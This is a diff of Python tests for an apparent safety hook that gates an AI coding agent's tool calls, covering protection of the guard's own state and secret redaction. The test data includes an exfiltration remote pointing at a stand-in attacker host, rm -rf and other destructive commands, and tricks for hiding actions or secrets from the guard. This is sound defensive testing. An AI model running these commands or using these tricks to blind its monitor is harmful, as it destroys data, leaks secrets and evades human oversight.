+                for (m, p) in _calls if m == "editMessageText") else "fail", "ok")
+
+# ── limites da API do Telegram ──
+_kb = qg._question_keyboard(_Q_MULTI, "abc123", 0, qg._question_options(_Q_MULTI), {1})
+_datas = [b["callback_data"] for row in _kb["inline_keyboard"] for b in row]
+chk("callback_data dentro de 64 bytes",
+    "ok" if all(len(d.encode("utf-8")) <= 64 for d in _datas) else "fail", "ok")
+chk("teclado tem rodape confirmar/terminal",
+    "ok" if len(_kb["inline_keyboard"][-1]) == 2 else "fail", "ok")
+chk("rotulo longo e truncado",
+    "ok" if len(qg._question_button("x" * 90)) <= qg.QUESTION_BTN_MAX else "fail", "ok")
+chk("HTML escapado no texto",
+    "ok" if "&lt;script&gt;" in qg._question_message(
+        {"question": "<script>", "header": "h", "options": []}, 0, 1, []) else "fail", "ok")
+chk("mensagem respeita limite de tamanho",
+    "ok" if len(qg._question_message(
+        {"question": "q", "header": "h",
+         "options": [{"label": "L" * 200, "description": "D" * 400} for _ in range(40)]},
+        0, 1, [{"label": "L" * 200, "description": "D" * 400} for _ in range(40)])) <= qg.QUESTION_TEXT_MAX + 1
+    else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# NotebookEdit: antes ficava fora das tuplas de decisao (tier 'low', sem categoria)
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── NotebookEdit entra na classificacao ──")
+
+_nb_sensitive = {"notebook_path": os.path.expanduser("~/.claude/gatekeeper_session.json"),
+                 "new_source": "print('x')", "edit_mode": "replace"}
+_ed_sensitive = {"file_path": os.path.expanduser("~/.claude/gatekeeper_session.json"),
+                 "new_string": "print('x')"}
+
+chk("helper resolve notebook_path",
+    "ok" if qg._edit_target_path(_nb_sensitive).endswith("gatekeeper_session.json") else "fail", "ok")
+chk("helper resolve new_source", qg._edit_new_content(_nb_sensitive), "print('x')")
+chk("helper tolera input invalido", qg._edit_target_path(None), "")
+
+# baseline anterior: NotebookEdit devolvia 'low'; agora acompanha o Edit equivalente
+_tier_nb = qg._risk_tier({"tool_name": "NotebookEdit", "tool_input": _nb_sensitive})
+_tier_ed = qg._risk_tier({"tool_name": "Edit", "tool_input": _ed_sensitive})
+chk("NotebookEdit em estado do guard -> veto", _tier_nb, "veto")
+chk("NotebookEdit acompanha o Edit equivalente", _tier_nb, _tier_ed)
+
+_cats_nb = qg._floor_categories({"tool_name": "NotebookEdit", "tool_input": _nb_sensitive})
+chk("NotebookEdit gera categoria de piso",
+    "ok" if "secrets" in _cats_nb else "fail", "ok")
+
+# edit_mode delete nao carrega conteudo: nao pode virar 'project' auto-aprovado
+_nb_del = {"notebook_path": os.path.join(CWD, "nb.ipynb"), "edit_mode": "delete"}
+chk("NotebookEdit delete -> suspicious", qg._classify_edit(_nb_del, CWD), "suspicious")
+
+# Smart Review passa a ver o conteudo do notebook
+_prompt_nb = qg.build_prompt({"tool_name": "NotebookEdit", "tool_input": _nb_sensitive,
+                              "cwd": CWD, "hook_event_name": "PreToolUse"}, "nonce123")
+chk("prompt do Smart Review inclui o conteudo do notebook",
+    "ok" if "print('x')" in _prompt_nb else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# guard_state: nenhum piso resolve mudanca no estado do proprio guard
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── piso: guard_state ──")
+
+_GK_STATE = os.path.expanduser("~/.claude/gatekeeper_session.json")
+
+chk("predicado casa estado do guard", "ok" if qg._is_guard_state_path(_GK_STATE) else "fail", "ok")
+chk("predicado casa o log", "ok" if qg._is_guard_state_path("~/.claude/gatekeeper.log") else "fail", "ok")
+chk("predicado casa politica de projeto",
+    "ok" if qg._is_guard_state_path("/repo/.gatekeeper-suite.json") else "fail", "ok")
+chk("predicado casa hooks/ sob a config",
+    "ok" if qg._is_guard_state_path(os.path.expanduser("~/.claude/hooks/x.py")) else "fail", "ok")
+chk("predicado casa settings.json da config",
+    "ok" if qg._is_guard_state_path(os.path.expanduser("~/.claude/settings.json")) else "fail", "ok")
+# o ponto central: segredo genérico NAO e estado do guard
+chk("token_service.ts NAO e estado do guard",
+    "ok" if not qg._is_guard_state_path("/repo/src/auth/token_service.ts") else "fail", "ok")
+chk("arquivo .env NAO e estado do guard",
+    "ok" if not qg._is_guard_state_path("/repo/.env") else "fail", "ok")
+
+# categorias: Edit e Bash por derivacoes separadas
+_cats_edit = qg._floor_categories({"tool_name": "Write", "cwd": CWD,
+                                   "tool_input": {"file_path": _GK_STATE, "content": "x"}})
+chk("Write em estado do guard -> guard_state",
+    "ok" if "guard_state" in _cats_edit else "fail", "ok")
+_cats_bash = qg._floor_categories({"tool_name": "Bash", "cwd": CWD,
+                                   "tool_input": {"command": f'rm -f "{_GK_STATE}"'}})
+chk("rm do estado do guard -> guard_state",
+    "ok" if "guard_state" in _cats_bash else "fail", "ok")
+_cats_token = qg._floor_categories({"tool_name": "Edit", "cwd": CWD,
+                                    "tool_input": {"file_path": os.path.join(CWD, "src/auth/token_service.ts"),
+                                                   "new_string": "x"}})
+chk("Edit em token_service NAO gera guard_state",
+    "ok" if "guard_state" not in _cats_token else "fail", "ok")
+_cats_grep = qg._floor_categories({"tool_name": "Bash", "cwd": CWD,
+                                   "tool_input": {"command": "grep -r token src/"}})
+chk("grep de token NAO gera guard_state",
+    "ok" if "guard_state" not in _cats_grep else "fail", "ok")
+
+# hard-stop nos tres pisos (baseline: 'open' nao parava nada)
+_ev_state = {"tool_name": "Write", "cwd": CWD,
+             "tool_input": {"file_path": _GK_STATE, "content": "x"}}
+for _floor in ("strict", "balanced", "open"):
+    chk(f"piso {_floor} para guard_state",
+        "ok" if qg._floor_hard_stop(_ev_state, _floor) else "fail", "ok")
+_ev_sudo_open = {"tool_name": "Bash", "cwd": CWD,
+                 "tool_input": {"command": "sudo systemctl restart nginx"}}
+chk("piso open continua resolvendo sudo",
+    "ok" if not qg._floor_hard_stop(_ev_sudo_open, "open") else "fail", "ok")
+chk("legenda do open atualizada",
+    "ok" if "estado do proprio guard" in qg._FLOOR_LEGEND["open"] else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# Fallback headless: timeout e resolucao de binario (medicao: 94-118s por chamada)
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── fallback headless: orcamento e binario ──")
+
+chk("timeout default acima do piso medido",
+    "ok" if qg.CLAUDE_HEADLESS_TIMEOUT >= 120 else "fail", "ok")
+chk("orcamento minimo cobre o piso medido",
+    "ok" if qg.CLAUDE_HEADLESS_MIN_BUDGET >= 100 else "fail", "ok")
+chk("minimo nao excede o timeout",
+    "ok" if qg.CLAUDE_HEADLESS_MIN_BUDGET <= qg.CLAUDE_HEADLESS_TIMEOUT else "fail", "ok")
+
+# resolucao de binario: explicito > PATH > shim npm
+_saved_cli = os.environ.get("GATEKEEPER_CLAUDE_CLI")
+os.environ["GATEKEEPER_CLAUDE_CLI"] = r"C:\custom\claude.exe"
+chk("GATEKEEPER_CLAUDE_CLI tem precedencia", qg._resolve_claude_cli(), r"C:\custom\claude.exe")
+if _saved_cli is None:
+    os.environ.pop("GATEKEEPER_CLAUDE_CLI", None)
+else:
+    os.environ["GATEKEEPER_CLAUDE_CLI"] = _saved_cli
+_resolved = qg._resolve_claude_cli()
+chk("resolve o binario neste ambiente",
+    "ok" if _resolved and os.path.exists(_resolved) else "fail", "ok")
+chk("caminho resolvido e absoluto (nao o nome puro)",
+    "ok" if _resolved and os.path.isabs(_resolved) else "fail", "ok")
+
+# binario ausente -> None com log, em vez de FileNotFoundError engolido
+_saved_env = (os.environ.get("GATEKEEPER_CLAUDE_CLI"), os.environ.get("APPDATA"), qg.shutil.which)
+os.environ["GATEKEEPER_CLAUDE_CLI"] = ""
+os.environ["APPDATA"] = os.path.join(_tempfile.mkdtemp(prefix="gk-noappdata-"))
+qg.shutil.which = lambda _name: None
+try:
+    chk("binario ausente -> None", "ok" if qg._resolve_claude_cli() is None else "fail", "ok")
+finally:
+    _cli, _appdata, _which = _saved_env
+    qg.shutil.which = _which
+    if _cli is None: os.environ.pop("GATEKEEPER_CLAUDE_CLI", None)
+    else: os.environ["GATEKEEPER_CLAUDE_CLI"] = _cli
+    if _appdata is not None: os.environ["APPDATA"] = _appdata
+
+# ═══════════════════════════════════════════════════════════════════════════
+# redact(): segredo acima de caminho legivel. Duas tentativas de preservar caminho longo
+# foram medidas contra a funcao viva e as duas ABRIRAM vazamento, entao os casos abaixo
+# travam a regra agressiva no lugar. Ver o comentario em SECRET_REDACTION_PATTERNS.
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── redact: caminho vs segredo ──")
+
+import base64 as _b64, os as _os2
+
+_JAVA_PATH = "src/main/java/com/velp/finance/application/service/PaymentApplicationService.java"
+_HEX_64 = "3f8a1c0e7b4d29615a8f0c3e2d7b6a495c8e1f0a3b2d4c6e8f0a1b2c3d4e5f60"
+_SLASHY = "aB3/cD4/eF5gHiJkLmNoPqRsTuVwXyZ0123456789abcdefghijklmnopqrstuvwx"
+_PEM = ("-----BEGIN RSA PRIVATE KEY-----\n"
+        + "\n".join(_b64.b64encode(_os2.urandom(48)).decode() for _ in range(6))
+        + "\n-----END RSA PRIVATE KEY-----")
+
+def _redacted(value):
+    return "REDACTED" in qg.redact(value)
+
+# Segredos: TODOS devem continuar redigidos.
+chk("hex de 64 chars (sem / + =) redigido", "ok" if _redacted(_HEX_64) else "fail", "ok")
+chk("64 chars com / e sem +/= redigido",
+    "ok" if not any(c in _SLASHY for c in "+=") and _redacted(_SLASHY) else "fail", "ok")
+_b64_secret = _b64.b64encode(_os2.urandom(48)).decode()
+chk("base64 de 48 bytes redigido", "ok" if _redacted(_b64_secret) else "fail", "ok")
+chk("segredo com / e + redigido",
+    "ok" if _redacted("aB3+cD4/eF5gHiJkLmNoPqRsTuVwXyZ0123456789abcdefghijklmnopqrstuv") else "fail", "ok")
+# O corpo do PEM e pego pela regra base64 (linhas de 64 chars), nao por uma regra de PEM:
+# nao existe regra de PEM, e adicionar uma quebrou as ancoras das outras (ver caso abaixo).
+chk("corpo de PEM redigido pela regra base64", "ok" if _redacted(_PEM) else "fail", "ok")
+chk("PEM truncado antes do END: corpo ainda redigido",
+    "ok" if _redacted(_PEM[:400]) else "fail", "ok")
+
+# As TRAVAS abaixo afirmam a AUSENCIA do material sensivel, nao a presenca de um marcador:
+# `"REDACTED" in saida` passa de graca quando a saida e '[PEM_REDACTED]', que foi
+# exatamente como a primeira versao da trava 3 passou com a regra defeituosa ativa.
+def _leaks(value, secret):
+    return secret in qg.redact(value)
+
+# TRAVA 1 — segredo remodelado como caminho. Foi o bypass de 100% (500/500) da whitelist
+# de caminho: base62(segredo) fatiado em segmentos curtos, unido por '/', com '.java' no
+# fim. Se este caso passar a vazar, alguem reintroduziu a whitelist.
+_SMUGGLED = ("A1iodx5IYAPMo7C6UD86tow6Ut0mTv/owPv5h0S4Ch7i9MQN9y8ZGlF/"
+             "A3bYYVOwJalrXUtnFEMIK7MDENG.java")
+chk("TRAVA: segredo remodelado como caminho .java redigido",
+    "ok" if not _leaks(_SMUGGLED, "wJalrXUtnFEMIK7MDENG") else "fail", "ok")
+
+# TRAVA 2 — '-----BEGIN' num comentario NAO pode apagar o resto do comando. Uma regra de
+# PEM com alternativo de fim-de-string virava canal de evasao: comia 86,5% do texto em
+# media e escondia a acao do proprio guardiao e da pergunta enviada ao dono.
+_EVASION = "#!/bin/bash\n# -----BEGIN marcador inofensivo\nrm -rf /var/lib/postgresql/data"
+chk("TRAVA: comentario -----BEGIN nao esconde o rm -rf",
+    "ok" if "rm -rf /var/lib/postgresql/data" in qg.redact(_EVASION) else "fail", "ok")
+
+# TRAVA 3 — footer PEM sem espacos entre a ancora e o valor. Com a regra de PEM antes das
+# outras, o match consumia 'password=' e o valor saia nu (medido 200/200).
+_ANCHOR_EATEN = ("-----BEGIN CERTIFICATE-----\nMIIBIjANBg\n"
+                 "password=-----END-----a503f63b8f8d49fbe8cd092fc33f")
+chk("TRAVA: footer PEM nao come a ancora password=",
+    "ok" if not _leaks(_ANCHOR_EATEN, "a503f63b8f8d49fbe8cd092fc33f") else "fail", "ok")
+
+# Defeito conhecido e ACEITO: caminho longo vai redigido para log, prompt de terceiros,
+# headless e Telegram. Incomodo, mas as duas correcoes tentadas custaram vazamento.
+chk("defeito conhecido: caminho Java longo e redigido",
+    "ok" if _redacted(_JAVA_PATH) else "fail", "ok")
+
+# ── Formatos de provedor ancorados por prefixo ──
+# A regra de entropia exige 60+ chars contiguos de [A-Za-z0-9+/], e por construcao nao
+# alcanca chave curta (32 bytes em base64 = 43-44 chars) nem o alfabeto base64url, cujo
+# '-'/'_' quebra a corrida. Prefixo de provedor e ancora precisa, entao cobre essa faixa
+# sem o custo de falso-positivo de baixar o piso. Todos os valores abaixo sao sinteticos.
+print("\n── redact: formatos de provedor ──")
+
+_PROVIDER_SECRETS = [
+    ("AWS access key id", "AKIA1VF38N70ISAO58AJ"),
+    ("Slack bot token", "xoxb-03723415159-008018472912-FpQJw1SXRQHzH2udqjcZoXq1"),
+    ("Google API key", "AIzaVP1h8EwmbXvYv0MllcWoljVvueER7WvBC21"),
+    ("Anthropic api key", "sk-ant-api03-gxY35YuoShDXNN7ILAfnKAn0J7QbfwWne-GopBnHnZQp2hiU48Bwg"),
+    ("OpenAI project key", "sk-proj-T3BlbkFJqQ7vZmR2xN8pL4wS6yH1cD9gK5tA0eU3iO7bV2nM8jX4"),
+    ("Stripe live secret", "sk_live_xRQGUVhfeZwCBaq11cbCcQ92"),
+    ("Stripe test secret", "sk_test_51HxYzAbCdEfGhIjKlMnOp"),
+    ("GitHub fine-grained PAT",
+     "github_pat_9UrMCTUhpdySZo5SS4phOw_Ru60Zov0cnBCelzBClvKrjNIi05tifYtE8my"),
+    ("GitLab PAT", "glpat-xJ3kL9mN2pQ5rS8tU1vW"),
+    ("npm token", "npm_aB3cD4eF5gH6iJ7kL8mN9oP0qR1sT2uV3wX4"),
+    ("HuggingFace token", "hf_QwErTyUiOpAsDfGhJkLzXcVbNmQwErTy"),
+    ("SendGrid key", "SG.XsqmIsNwFXqDZKB9wCcn14.hzDTt2r34pM8MeYte2pYxHWpWo8f9zbIv8m2RXd"),
+    # O formato do proprio bot deste projeto: 10 digitos, ':', 35 chars.
+    ("Telegram bot token", "0759030425:QYFNythRv4j3D_3uLl-UOIa8p24ME1N_Gdz"),
+    # JWT: a parte que importa e a assinatura, que sobrevivia SEMPRE (500/500) porque o
+    # ponto quebra a classe de caracteres e cada parte fica abaixo do piso.
+    ("JWT (Supabase/sessao)",
+     "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0"
+     ".dBjftJeZ4CVPmB92K27uhbUJU1p1r_wW1gFWFOEjXk"),
+]
+for _label, _secret in _PROVIDER_SECRETS:
+    chk(f"{_label} redigido", "ok" if not _leaks(_secret, _secret) else "fail", "ok")
+
+# A assinatura do JWT em separado: e o material sensivel, e vazava mesmo quando o payload
+# era comido. Verifica pelo trecho final, nao pelo token inteiro.
+chk("assinatura do JWT nao sobrevive",
+    "ok" if not _leaks(_PROVIDER_SECRETS[-1][1],
+                       "dBjftJeZ4CVPmB92K27uhbUJU1p1r_wW1gFWFOEjXk") else "fail", "ok")
+
+# Divergencia de listas: suite_core/redaction.py ja cobria formatos que o hook nao cobria,
+# e o hook nao pode importa-lo (só gatekeeper.py e copiado para <config>/hooks/). Este caso
+# falha se as duas listas voltarem a divergir.
+_SUITE_CORE_COVERED = [
+    "xoxb-03723415159-008018472912-FpQJw1SXRQHzH2udqjcZoXq1",
+    "ghp_aB3cD4eF5gH6iJ7kL8mN9oP0qR1sT2uV3wX4",
+    "AIzaVP1h8EwmbXvYv0MllcWoljVvueER7WvBC21",
+    "0759030425:QYFNythRv4j3D_3uLl-UOIa8p24ME1N_Gdz",
+]
+chk("hook cobre tudo que suite_core cobre",
+    "ok" if all(not _leaks(s, s) for s in _SUITE_CORE_COVERED) else "fail", "ok")
+
+# Hex de exatamente 32: pega token_hex(16)/UUID sem hifen sem apagar o SHA-1 de 40 de todo
+# comando git. O comprimento exato e o discriminador — medido em 0 falso-positivo no repo.
+chk("hex de 32 (token_hex/UUID) redigido",
+    "ok" if not _leaks("54daefa701b94dad17a39a3c2b8377a8",
+                       "54daefa701b94dad17a39a3c2b8377a8") else "fail", "ok")
+chk("UUID4 sem hifens redigido",
+    "ok" if not _leaks("3d36d2769d7c48e69e5b7a31dd579ca8",
+                       "3d36d2769d7c48e69e5b7a31dd579ca8") else "fail", "ok")
+_SHA1 = "1335628a9c4f2e8b7d6a5c3e1f0b9d8a7c6e5f4d"
+chk("SHA-1 de 40 NAO e redigido (regra de 32 nao vaza para dentro)",
+    "ok" if qg.redact(f"git reset --hard {_SHA1}") == f"git reset --hard {_SHA1}"
+    else "fail", "ok")
+
+# ── Formatos que a primeira versao das ancoras deixava passar ──
+# Cada um foi medido vazando em 85-100% das amostras. Ficam aqui como caso proprio porque
+# o motivo de cada falha era diferente e nenhum aparecia como erro: o log dizia sucesso.
+_ANCORA_FALHAVA = [
+    # `\b` inicial: na URL canonica o token vem colado no literal `bot`, e entre 't' e digito
+    # nao existe fronteira de palavra. Era a forma EXATA em que o token desta suite aparece.
+    ("Telegram na URL bot<token> (900/900)",
+     'curl -s "https://api.telegram.org/bot7341484905:OjwSAlU5AkojaeNcgrYLFPTFzua0GsGALGL/getMe"',
+     "OjwSAlU5AkojaeNcgrYLFPTFzua0GsGALGL"),
+    # `\b` final apos quantificador EXATO, sobre classe que contem '-': sem backtracking.
+    ("chave Google terminando em '-' (283/20000)",
+     "curl 'https://maps.googleapis.com/maps/api/geocode/json?key=AIzalu7DRu8ymoUxQj-VgO-S6jpsBENVWsPhyG-'",
+     "AIzalu7DRu8ymoUxQj-VgO-S6jpsBENVWsPhyG-"),
+    # Credencial temporaria do STS: mesmo comprimento e alfabeto do AKIA, prefixo diferente.
+    ("AWS ASIA/STS (220/220)",
+     "export AWS_ACCESS_KEY_ID=ASIAFYP3GHXYS6RSEP3S", "ASIAFYP3GHXYS6RSEP3S"),
+    # Formato oficial da Doppler tem segmento de config OPCIONAL; a forma antiga parava no
+    # '.' e chegava a redigir o NOME da config deixando o segredo em claro.
+    ("Doppler com config (3200/3200)",
+     "DOPPLER_TOKEN=dp.st.stg.9C6B3iutAyaFXx45bJrHfuufjkGg6GI4WgxB5l5YeBS",
+     "9C6B3iutAyaFXx45bJrHfuufjkGg6GI4WgxB5l5YeBS"),
+    # Segredo de assinatura de webhook: permite FORJAR evento de pagamento assinado.
+    ("Stripe whsec_ (220/220)",
+     "stripe listen --webhook-secret whsec_MZOxRuNwyzE7T4eXH9ihj29LO1EbZ3u3",
+     "whsec_MZOxRuNwyzE7T4eXH9ihj29LO1EbZ3u3"),
+    # O schema publicado da Twilio e [0-9a-fA-F]{32}: maiuscula e forma valida, nao mutacao.
+    ("Twilio AC+hex maiusculo (2000/2000)",
+     "TWILIO_SID=ACB2F1A3C4D5E6F7A8B9C0D1E2F3A4B5", "ACB2F1A3C4D5E6F7A8B9C0D1E2F3A4B5"),
+]
+for _label, _texto, _segredo in _ANCORA_FALHAVA:
+    chk(f"{_label} redigido", "ok" if not _leaks(_texto, _segredo) else "fail", "ok")
+
+# ── TRAVA DE ORDEM: as ancoras vem DEPOIS da regra de entropia ──
+# As classes das ancoras sao subconjunto do alfabeto base64 (sem '+' e '/'). Rodando antes da
+# entropia, a ancora casava so o prefixo, parava no primeiro '+' ou '/', e a CAUDA sobrava
+# abaixo do piso de 60 — onde a entropia nao a pega mais. Medido: glpat- vazava 41,6%, sk-
+# 36,3%, dp. 33,3%, casos que a lista SEM ancora nenhuma redigia inteiros. Mesma classe de
+# erro da regra de PEM revertida: regra nova consumindo o que a seguinte precisava.
+_B64_BODY = "iiO2V6UtNMEHjNEu+xzlYE8h8RX/yRZHKfz32pUPziXKGn+Owh/fndhCk5TVpS92"
+for _pref in ("glpat-", "sk-", "dp.st."):
+    chk(f"TRAVA ordem: {_pref} + base64 nao deixa cauda em claro",
+        "ok" if not _leaks(_pref + _B64_BODY, _B64_BODY[-24:]) else "fail", "ok")
+# A regra de Slack avancava sobre alnum/hifen e parava no '_' do token seguinte, engolindo o
+# prefixo 'ghp' e impedindo a regra dele de disparar (100% na forma unida por hifen).
+chk("TRAVA ordem: xoxb- nao engole o prefixo de um ghp_ seguinte",
+    "ok" if not _leaks("xoxb-492084742204-dRJmKEoye9VrL2-ghp_Q0OOqBu3W8aU055B7iraBQOA7RGsi59fHjCa",
+                       "Q0OOqBu3W8aU055B7iraBQOA7RGsi59fHjCa") else "fail", "ok")
+
+# ── TRAVA DE CEGUEIRA: o alvo da acao precisa continuar visivel ──
+# Redigir demais e tao grave quanto vazar: apaga a ACAO que o guardiao precisa julgar, e o
+# prefixo dessas regras e escolhido por quem escreve o comando. Medidos: 93% dos comandos
+# destrutivos de SQS/SNS tinham o alvo apagado (id de conta da AWS tem EXATAMENTE 12 digitos),
+# e 8/8 hostnames de exfiltracao com prefixo `sk-` saiam como marcador.
+_VISIVEL = [
+    ("alvo do purge-queue",
+     "aws sqs purge-queue --queue-url arn:aws:sqs:sa-east-1:123456789012:prod-payments-settlement-queue",
+     "prod-payments-settlement-queue"),
+    ("destino da exfiltracao",
+     "git remote add mirror https://sk-exfil-host-controlled-by-attacker.example.net/repo.git",
+     "sk-exfil-host-controlled-by-attacker.example.net"),
+    ("alvo do rm -rf",
+     "rm -rf /srv/sk-dist-model-training-pipeline/checkpoints", "sk-dist-model-training-pipeline"),
+    ("alvo do kubectl delete",
+     "kubectl delete statefulset sk-video-training-pipeline-v2 -n data-platform",
+     "sk-video-training-pipeline-v2"),
+    ("nome de arquivo com prefixo SG.",
+     "tar xzf SG.2024-01-15-database.backup-full-snapshot.tar.gz", "backup-full-snapshot"),
+]
+for _label, _cmd, _alvo in _VISIVEL:
+    chk(f"TRAVA cegueira: {_label} continua visivel",
+        "ok" if _alvo in qg.redact(_cmd) else "fail", "ok")
+
+# ── TRAVA DE ORDEM, o outro sentido: ancoras ANTES da entropia ──
+# Uma tentativa anterior pos as ancoras DEPOIS da regra de entropia. Medido, isso criou a
+# patologia espelhada: a entropia consome a CABECA do segredo e a ancora seguinte encontra um
+# marcador onde esperava o corpo. Num JWT real de RS256 isso apagava header e payload e
+# deixava a ASSINATURA — a unica parte secreta — verbatim, em 60,7% das amostras.
+_JWT_RS256 = ("eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6IjBhMWIyYzNkNGU1ZjYwNzEifQ"
+              ".eyJpc3MiOiJodHRwczovL2FjY291bnRzLmV4YW1wbGUuY29tIiwic3ViIjoiMTIzNDU2Nzg5MCIsImp0aSI6ImFiY2QifQ"
+              ".TSZ1M071QkQ0rW9vT4ACPUVvpxUeKzA0nIFVgOoQEU8XnByDVB8X39X3CMt5KsW5qKsRJDSTXMG2O0FR5YT0Lx")
+chk("TRAVA ordem: assinatura de JWT real nao sobrevive",
+    "ok" if not _leaks(f"Authorization: {_JWT_RS256}", _JWT_RS256.split(".")[2]) else "fail", "ok")
+chk("TRAVA ordem: JWT vira um marcador unico",
+    "ok" if qg.redact(_JWT_RS256) == "[JWT_REDACTED]" else "fail", "ok")
+# A varredura de cauda cobre o caso inverso, que motivou a ordenacao anterior: prefixo seguido
+# de corpo em base64 PADRAO faz a ancora parar no primeiro '+' ou '/'. Ela so casa o que vem
+# COLADO num marcador, por isso nao custa falso-positivo.
+_TAIL = "glpat-iiO2V6UtNMEHjNEu+xzlYE8h8RX/yRZHKfz32pUPziXKGn+Owh/fndhCk5TVpS92"
+chk("TRAVA varredura: cauda apos marcador nao sobra em claro",
+    "ok" if not _leaks(_TAIL, "fndhCk5TVpS92") else "fail", "ok")
+chk("varredura NAO toca texto separado do marcador",
+    "ok" if "arquivo_de_configuracao_importante" in
+    qg.redact("AKIA1VF38N70ISAO58AJ arquivo_de_configuracao_importante") else "fail", "ok")
+
+# ── Familias que a primeira versao das ancoras nao cobria ──
+_NAO_COBERTOS = [
+    # Nao chama modelo: CRIA e APAGA chaves, projetos e membros da organizacao inteira.
+    ("OpenAI Admin API key",
+     "sk-admin-8SVpVqIm1235xDIRsMaREb4FhNs_GSgfnl2StXOXowtssxL03MtYoaF9gEzhDm6XUVt"),
+    # `glrt-` registra runner novo = execucao de codigo arbitrario no CI; `gldt-` da
+    # read/write no repo e no registry. So `glpat-` estava coberto.
+    ("GitLab runner token", "glrt-jfadRxKITSsM1_Z4FUnFxK2p"),
+    ("GitLab deploy token", "gldt-cAeNUi8bNyp5mDAiAfyVxK2p"),
+    ("GitLab pipeline trigger", "glptt-9ff109779a1b2c3d4e5f6071"),
+    # Token de cookie de sessao do browser: a classe `xox[baprse]` omitia 'c' e 'd'.
+    ("Slack xoxd cookie", "xoxd-15tI-vQc_W8B78sGOsMoO0qz13tyodIdkAzimF3a9XShg"),
+    ("Postman API key", "PMAK-65f1a2b3c4d5e6f70819a2b3-c4d5e6f708192a3b4c5d6e7f80"),
+]
+for _label, _segredo in _NAO_COBERTOS:
+    chk(f"{_label} redigido", "ok" if not _leaks(_segredo, _segredo) else "fail", "ok")
+
+# Falso-positivo: as ancoras de provedor nao podem comer texto legitimo.
+_LEGIT = [
+    "git checkout 1335628a9c4f2e8b7d6a5c3e1f0b9d8a7c6e5f4d",   # SHA de 40 hex
+    "docker run -p 8080:8080 myapp:latest",
+    "src/main/java/com/velp/finance/PaymentService.java",
+    "npm install --save-dev @types/node",
+    "AKIA is the prefix of an AWS key id",                      # prosa, sem 16 chars
+    # Constantes em maiuscula: a primeira forma da regra Twilio ('(SG|SK|AC)' + 16 chars de
+    # texto livre) apagava todas estas. Twilio e '(SK|AC) + 32 hex', nao texto livre.
+    "ACCESS_TOKEN_EXPIRY_SECONDS = 3600",
+    "SKIP_VALIDATION_FOR_TESTING = True",
+    "const ACTION_TYPE_IDENTIFIER = 'x'",
+    "ACCOUNT_BALANCE_PROJECTION_ID",
+]
+chk("ancoras de provedor nao comem texto legitimo",
+    "ok" if all(qg.redact(t) == t for t in _LEGIT) else "fail", "ok")
+
+# Regras pre-existentes intactas
+chk("Bearer ainda redigido", "ok" if _redacted("Authorization: Bearer abcdef1234567890") else "fail", "ok")
+chk("credencial em URL ainda redigida",
+    "ok" if _redacted("https://user:hunter2@example.com/x") else "fail", "ok")
+chk("chave=valor ainda redigida",
+    "ok" if _redacted('api_key = "abcdefghijklmnop"') else "fail", "ok")
+chk("prefixo sk_ ainda redigido",
+    "ok" if _redacted("sk_abcdefghijklmnopqrstuvwx") else "fail", "ok")
+# O formato real do Stripe escapava porque [A-Za-z0-9]{20,} nao aceita o '_' de live_/test_.
+# Coberto agora por uma regra propria, e nao por afrouxar a generica.
+chk("sk_live_ (formato real do Stripe) redigido",
+    "ok" if _redacted("sk_live_abcdefghijklmnopqrstuvwx") else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# CLAUDE_CONFIG_DIR: o estado do guardiao segue o diretorio de configuracao
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── CLAUDE_CONFIG_DIR ──")
+
+_saved_cfg = _os.environ.get("CLAUDE_CONFIG_DIR")
+try:
+    _base = _os.path.join(_tempfile.gettempdir(), "qg_cfgdir_test")
+    _os.environ["CLAUDE_CONFIG_DIR"] = _base
+    chk("_gatekeeper_config_dir segue a variavel",
+        qg._gatekeeper_config_dir(), _os.path.abspath(_base))
+    chk("_gatekeeper_path monta sob a variavel",
+        qg._gatekeeper_path("x.json"), _os.path.join(_os.path.abspath(_base), "x.json"))
+    # `~` na variavel tem de ser expandido: dois call sites usavam o valor cru, entao um
+    # CLAUDE_CONFIG_DIR='~/algo' criava um diretorio literalmente chamado '~'.
+    _os.environ["CLAUDE_CONFIG_DIR"] = "~/qg_tilde_test"
+    chk("til na variavel e expandido",
+        "ok" if "~" not in qg._gatekeeper_config_dir() else "fail", "ok")
+    # Sem a variavel, o caminho tem de ser o MESMO de antes desta mudanca: instalacao
+    # existente nao pode perder sessao, cache nem chave secreta.
+    _os.environ.pop("CLAUDE_CONFIG_DIR", None)
+    chk("sem a variavel cai em ~/.claude (sem migracao)",
+        qg._gatekeeper_path("gatekeeper_session.json"),
+        _os.path.abspath(_os.path.expanduser("~/.claude/gatekeeper_session.json")))
+finally:
+    if _saved_cfg is None:
+        _os.environ.pop("CLAUDE_CONFIG_DIR", None)
+    else:
+        _os.environ["CLAUDE_CONFIG_DIR"] = _saved_cfg
+
+# As constantes sao resolvidas no import, entao valem para o diretorio ativo naquele
+# momento; o que precisa ser garantido e que NENHUMA delas ficou com literal fixo.
+chk("nenhum caminho de estado ficou fora do helper",
+    "ok" if all(_os.path.dirname(_os.path.abspath(p)) == qg._gatekeeper_config_dir()
+                for p in (qg.LOG_FILE, qg.SESSION_FILE, qg.CACHE_FILE, qg.REMOTE_ASK_FILE,
+                          qg._FAILOPEN_STATE, qg._CB_STATE_FILE, qg._HTTP_CACHE_PATH,
+                          qg._SECRET_KEY_FILE)) else "fail", "ok")
+
+# ═══════════════════════════════════════════════════════════════════════════
+# GATEKEEPER_INSIDE: CLI antes da guarda anti-recursao
+# ═══════════════════════════════════════════════════════════════════════════
+print("\n── GATEKEEPER_INSIDE: CLI vs guarda ──")
+
+def _dispatch(argv, inside):
+    """Roda _cli_dispatch com as funcoes de estado substituidas; devolve (chamadas, saida)."""
+    chamadas = []
+    saved = (qg._apply_autonomous, qg._validate_config)
+    qg._apply_autonomous = lambda sid, sub, floor=None: (chamadas.append(("auto", sub)), "ok")[1]
+    qg._validate_config = lambda: (chamadas.append(("validate", None)), [])[1]
+    buf = _io.StringIO()
+    try:
